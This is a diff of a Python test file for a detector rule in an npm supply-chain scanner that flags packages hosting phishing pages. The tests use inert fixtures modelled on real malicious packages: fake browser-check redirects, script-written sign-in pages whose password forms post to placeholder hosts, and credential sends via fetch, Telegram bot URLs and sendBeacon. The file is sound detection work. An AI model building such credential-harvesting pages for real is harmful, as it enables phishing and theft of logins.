@@ -1,15 +1,34 @@
-"""`static.html-redirector`: a tiny package whose entry is a web page that fetches a value,
-decrypts it and redirects the visitor.
+"""`static.html-redirector`: version 1's tiny package whose entry is a web page that fetches a
+value, decrypts it and redirects the visitor, and version 2's hosted page (step 4 W19): a small
+package with an HTML or JavaScript file that navigates to an external URL, holds a password
+form that sends, or writes a whole page.
 
-Fixtures are short, inert pages in the shape of the `bfvkjmeikpwhqxc` / `@isla5mic/aasics`
-template (a made-up dead-drop host, no key, no target); nothing here runs or is served.
+Fixtures are short, inert pages: version 1's in the shape of the `bfvkjmeikpwhqxc` /
+`@isla5mic/aasics` template (a made-up dead-drop host, no key, no target), version 2's in the
+shapes of `uniswappols` (a fake browser check that redirects through a constant), the
+`redirect-*` (beamglea) packages, `m0m0x01d` (a meta refresh) and `govo` (a sign-in page written
+by a script; built from the brief's description of it, not read). Every host is under
+`example.invalid`; nothing here runs or is served.
 """
 
 import json
 
+from hypothesis import given
+from hypothesis import strategies as st
+
 from kitsunox.core.models import PackageVersionRef, PublishInfo, Severity, VersionSnapshot
 from kitsunox.ecosystems.npm.rules.artifact import RULES as NPM_ARTIFACT_RULES
-from kitsunox.ecosystems.npm.rules.hosted_page import HtmlRedirector, html_entries
+from kitsunox.ecosystems.npm.rules.hosted_page import (
+    MAX_CODE_FILES,
+    MAX_SHAPE_BYTES,
+    HtmlRedirector,
+    external_host,
+    hosted_page,
+    html_entries,
+    shipped_files,
+    value_head,
+)
+from kitsunox.util.archive import ArtifactTree, OmittedFile
 
 SNAP = VersionSnapshot(
     ref=PackageVersionRef(ecosystem="npm", name="landing-x", version="1.0.0"),
@@ -97,3 +116,259 @@ def test_html_entries() -> None:
     manifest = _manifest(main="a.html", browser="./b.HTM", exports={".": "./c.js"})
     assert html_entries({**files, "package.json": manifest}, {}) == ["a.html", "b.HTM"]
     assert html_entries({**files, "package.json": b"[]"}, {}) == []
+
+
+def test_version_2() -> None:
+    assert HtmlRedirector.version == 2
+    (finding,) = HtmlRedirector().evaluate_artifact(SNAP, FILES)
+    assert finding.rule_version == 2
+    assert "unwanted" not in finding.explanation.lower()
+
+
+# --- Version 2: the hosted page (step 4 W19) -------------------------------------------------
+
+FAKE_CHECK = b"""<!DOCTYPE html><html><head><title>Security Check</title>
+<link rel="stylesheet" href="styles.css"></head><body>
+<h1>Checking your browser</h1><input type="checkbox" id="botCheck"> I am not a robot
+<script src="script.js"></script></body></html>
+"""
+# uniswappols's shape: the target is a constant, the navigation one variable away.
+CHECK_SCRIPT = b"""document.addEventListener('DOMContentLoaded', function() {
+    const checkbox = document.getElementById('botCheck');
+    const redirectUrl = 'https://landing.example.invalid';
+    checkbox.addEventListener('change', function() {
+        if (this.checked) {
+            setTimeout(() => {
+                window.location.href = redirectUrl;
+            }, 1000);
+        }
+    });
+});
+"""
+UNISWAPPOLS = {
+    "package.json": _manifest(main="index.html", type="module"),
+    "index.html": FAKE_CHECK,
+    "script.js": CHECK_SCRIPT,
+    "styles.css": b"body { margin: 0; }",
+}
+# govo's shape (from the brief: a sign-in page as HTML in a .js file): a script writes a whole
+# page with a password field and a form that posts it elsewhere.
+GOVO_SCRIPT = b"""document.write(`<!DOCTYPE html><html><head><title>Sign in to your account</title>
+</head><body><form method="post" action="https://collect.example.invalid/next.php">
+<input type="email" name="login"><input type="password" name="passwd">
+<input type="submit" value="Sign in"></form></body></html>`);
+"""
+GOVO = {"package.json": _manifest(main="index.js"), "index.js": GOVO_SCRIPT}
+# The beamglea `redirect-*` packages: a script for a page elsewhere to load from a CDN, the
+# target two declarations away.
+BEAMGLEA = b"""function processAndRedirect() {
+    var email = "someone@example.invalid";
+    var urlPath = "https://go.example.invalid/AbCdEf";
+    var finalUrl = urlPath + "#" + email;
+    window.location.href = finalUrl;
+}
+processAndRedirect();
+"""
+META = b"""<!DOCTYPE html><html><head><title>Redirecting...</title>
+<meta http-equiv="refresh" content="0; url=https://away.example.invalid/"></head>
+<body><a href="https://away.example.invalid/">click here</a></body></html>
+"""
+
+
+def _finding(files: dict[str, bytes]) -> str:
+    (finding,) = HtmlRedirector().evaluate_artifact(SNAP, files)
+    assert finding.severity is Severity.MEDIUM and finding.weight == 3.0
+    return finding.explanation
+
+
+def test_navigation_through_a_constant_uniswappols() -> None:
+    (finding,) = HtmlRedirector().evaluate_artifact(SNAP, UNISWAPPOLS)
+    assert "`script.js` sends the visitor to `landing.example.invalid`" in finding.explanation
+    assert "held in `redirectUrl`" in finding.explanation and "3 files" in finding.explanation
+    navigation, constant = finding.evidence
+    assert (navigation.path, navigation.line_start) == ("script.js", 7)
+    assert "window.location.href" in (navigation.snippet or "")
+    assert constant.line_start == 3 and "landing.example.invalid" in (constant.snippet or "")
+
+
+def test_a_credential_page_written_by_a_script_govo() -> None:
+    (finding,) = HtmlRedirector().evaluate_artifact(SNAP, GOVO)
+    assert "sends what is typed to `collect.example.invalid`" in finding.explanation
+    assert "writes a whole HTML page" in finding.explanation
+    assert "(1 file besides `package.json`" in finding.explanation
+    assert len(finding.evidence) == 3 and {e.path for e in finding.evidence} == {"index.js"}
+    # Each step alone is enough: the form in an HTML file, or the written page alone.
+    page = GOVO_SCRIPT.removeprefix(b"document.write(`").removesuffix(b"`);\n")
+    assert "password field" in _finding({"package.json": b"{}", "login.html": page})
+    assert "writes a whole" in _finding(
+        {"index.js": b"var p = '<html><body>Hello</body></html>'; document.writeln(p);"}
+    )
+
+
+def test_beamglea_and_a_meta_refresh() -> None:
+    files = {
+        "package.json": _manifest(main="beamglea.js"),
+        "beamglea.js": BEAMGLEA,
+        "notes.txt": b"python redirect_generator.py",  # documentation: not counted
+    }
+    assert "sends the visitor to `go.example.invalid` (a URL held in `finalUrl`)" in _finding(files)
+    assert "(a meta refresh)" in _finding({"package.json": _manifest(), "file.html": META})
+
+
+def test_a_literal_navigation() -> None:
+    for script in (
+        b"location.replace('https://x.example.invalid/?q=1');",
+        b'window.top.location = "//x.example.invalid";',
+        b"<button onclick=\"location.href='https://x.example.invalid'\">go</button>",
+        b"self.location = `https://x.example.invalid/${path}`;",
+        b"location.assign(\n  'http://x.example.invalid' + window.location.search\n);",
+    ):
+        assert "(a literal URL)" in _finding({"a.html": script}), script
+
+
+def test_a_megabyte_bundle_gives_nothing() -> None:
+    """The cap on the file is what keeps applications out: the design's three live hits were
+    bundles of 0.7-1.4 MB."""
+    filler = b"function f(a){return a+1}\n" * (1_000_000 // 26)
+    bundle = filler + CHECK_SCRIPT + b"var p = 'x'; " + b'<input type="password">; fetch(u);'
+    files = {**UNISWAPPOLS, "script.js": bundle}
+    assert len(bundle) > MAX_SHAPE_BYTES and _fire(files) == []
+    assert _fire({**UNISWAPPOLS, "script.js": CHECK_SCRIPT.ljust(MAX_SHAPE_BYTES)}) == [
+        "static.html-redirector"
+    ]
+    assert _fire({**UNISWAPPOLS, "script.js": CHECK_SCRIPT.ljust(MAX_SHAPE_BYTES + 1)}) == []
+
+
+def test_more_than_eight_files_besides_documentation() -> None:
+    extra = {f"img/{i}.png": b"\x89PNG" for i in range(MAX_CODE_FILES - 3)}
+    assert _fire({**UNISWAPPOLS, **extra}) == ["static.html-redirector"]  # 8
+    assert _fire({**UNISWAPPOLS, **extra, "img/x.png": b""}) == []  # 9
+    docs = {f"docs/{i}.html": b"" for i in range(20)} | {"README.md": b"", "LICENSE": b""}
+    docs |= {"test/a.js": b"", "examples/b.js": b"", "CHANGELOG.md": b"", "a.d.ts": b""}
+    assert _fire({**UNISWAPPOLS, **extra, **docs}) == ["static.html-redirector"]
+    # A page under docs/ is no hosted page: not read.
+    assert _fire({"package.json": _manifest(), "docs/index.html": META, "index.js": b""}) == []
+    assert _fire({"package.json": _manifest()}) == []  # nothing but package.json
+
+
+def test_a_partial_read_s_left_out_files_count() -> None:
+    tree = ArtifactTree(
+        files=dict(UNISWAPPOLS),
+        omitted=tuple(
+            OmittedFile(
+                path=f"bin/{i}", size=50_000_000, sha256="ab" * 32, mode=0o644, reason="binary"
+            )
+            for i in range(6)
+        ),
+    )
+    assert len(shipped_files(tree)) == MAX_CODE_FILES + 1
+    assert _fire(tree) == []  # type: ignore[arg-type]
+
+
+def test_what_is_not_a_hosted_page() -> None:
+    nothing = (
+        # the target from the visitor's query: an open redirect, not a hosted target
+        b"const u = new URLSearchParams(window.location.search).get('redir');"
+        b"window.location.href = u;",
+        b"function go(url) { window.location.href = url; }",
+        b"window.location.href = '/login';",
+        b"location.href = 'https://localhost:8080/';",
+        b"location.href = 'http://127.0.0.1/' + p; top.location = 'http://10.0.0.8/';",
+        b"location.href = 'http://intranet/';",
+        b"location.href = `https://${host}/x`;",
+        b"location.href = config.url; location.replace(getUrl());",
+        b"if (location.href == 'https://x.example.invalid') {}",
+        b'<meta http-equiv="refresh" content="5">',
+        b'<meta http-equiv="refresh" content="0; url=/next.html">',
+        b'<meta property="og:url" content="https://x.example.invalid/">',
+        # a password field that goes nowhere, and a send without a password
+        b'<input type="password" id="p"><script>check(p.value)</script>',
+        b"fetch('https://api.example.invalid/login', {body: JSON.stringify({user})});",
+        # a password field sent to the page's own host or a computed one: an application's
+        # page (the live false positives of the first scan: a CLI's local web UI, an OAuth
+        # approval page, an API console, a password-protected page)
+        b'<form method="post" action="/oauth/approve"><input type="password" name="p"></form>',
+        b'<Form method="post" action="?/add"><input type="password" bind:value={pw}></Form>',
+        b'<input type="password" class="bearer">; fetch(`${fullUrl}`, opts); fetch(t);',
+        b'<input type="password">; const api = "/v1/login"; fetch(api, {method: "POST"});',
+        # a fragment written, not a page
+        b"document.write('<p>Hello</p>'); document.write(banner);",
+    )
+    for text in nothing:
+        assert hosted_page("a.html", text.decode()) == (), text
+        assert _fire({"a.html": text}) == [], text
+
+
+def test_value_head() -> None:
+    text = "var a = 'https://x.example.invalid'; let b = a + '#'; const c = b; d = c;"
+    head = value_head(text, text.index("d = ") + 4)
+    assert head is None  # three declarations away
+    head = value_head(text, text.index("const c = ") + 10)
+    assert head is not None and head.via == ("b", "a") and head.text.startswith("https://x.")
+    assert head.at == text.index("'https")
+    assert value_head("x = new URL(u)", 4) is None and value_head("x = this.u", 4) is None
+    assert value_head("var a = b, c = 'lit'; f(c)", 24) is not None  # a list of declarations
+    assert value_head("var a = a; f(a)", 13) is None  # itself: bounded by the hops
+    wrapped = value_head("x = (\n  'https://a.example.invalid')", 3)  # parentheses, lines
+    assert wrapped is not None and wrapped.text.startswith("https://a.")
+
+
+def test_external_host() -> None:
+    assert external_host("https://Go.Example.Invalid./p") == "go.example.invalid"
+    assert external_host("//cdn.example.invalid") == "cdn.example.invalid"
+    assert external_host("http://8.8.8.8:80/") == "8.8.8.8"
+    for head in (
+        "https://localhost/",
+        "http://app.localhost",
+        "http://[::1]/",
+        "http://192.168.1.1",
+        "http://203.0.113.5",  # TEST-NET-3: reserved, not global
+        "http://intranet/",
+        "https://${h}.example.invalid",
+        "/relative",
+        "mailto:x@example.invalid",
+    ):
+        assert external_host(head) is None, head
+
+
+@given(
+    st.lists(
+        st.sampled_from(["README.md", "LICENSE", "docs/a.html", "test/b.js", "x.d.ts", "y.map"]),
+        max_size=12,
+    )
+)
+def test_documentation_never_changes_the_outcome(docs: list[str]) -> None:
+    """Documentation, tests and examples are neither counted nor read."""
+    for files in (UNISWAPPOLS, GOVO, {**UNISWAPPOLS, "script.js": b"var x = 1;"}):
+        before = _fire(files)
+        assert _fire({**files, **dict.fromkeys(docs, META)}) == before
+
+
+def test_version_1_s_template_is_kept() -> None:
+    """The decrypting redirector fires as before, with version 1's explanation, also where
+    version 2's scope would not have it (a page and a decrypting script in a 5-file package
+    whose navigation target is decrypted, not a literal)."""
+    (finding,) = HtmlRedirector().evaluate_artifact(SNAP, FILES)
+    assert "fetches a value, decrypts it" in finding.explanation
+    assert hosted_page("index.html", PAGE.decode()) == ()
+
+
+def test_credential_sends_that_count() -> None:
+    """A service that takes the data elsewhere, or a send whose URL is external."""
+    field = '<input type="password" name="p">'
+    for send, to in (
+        ("emailjs.send('service', 'template', params);", "emailjs"),
+        ("fetch('https://api.telegram.org/bot123:AA/sendMessage');", "api.telegram.org/bot"),
+        ("const hook = 'https://x.example.invalid/h'; fetch(hook, {method: 'POST'});", "x."),
+        ("$.ajax({ type: 'POST', url: 'https://x.example.invalid/next', data: d });", "x."),
+        ('$.post("//x.example.invalid/p", d);', "x."),
+        ("xhr.open('POST', 'https://x.example.invalid/p');", "x."),
+        ("navigator.sendBeacon('https://x.example.invalid/b', d);", "x."),
+        ("axios.post(`https://x.example.invalid/${id}`, d);", "x."),
+        ("form.action = 'https://x.example.invalid/a';", "x."),
+        ('<form action="https://x.example.invalid/next.php" method=post>', "x."),
+    ):
+        explanation = _finding({"login.js": f"{field}{send}".encode()})
+        assert f"sends what is typed to `{to}" in explanation, send
+    # The send must be in the same file as the field.
+    assert _fire({"a.html": field.encode(), "b.js": b"fetch('https://x.example.invalid');"}) == []
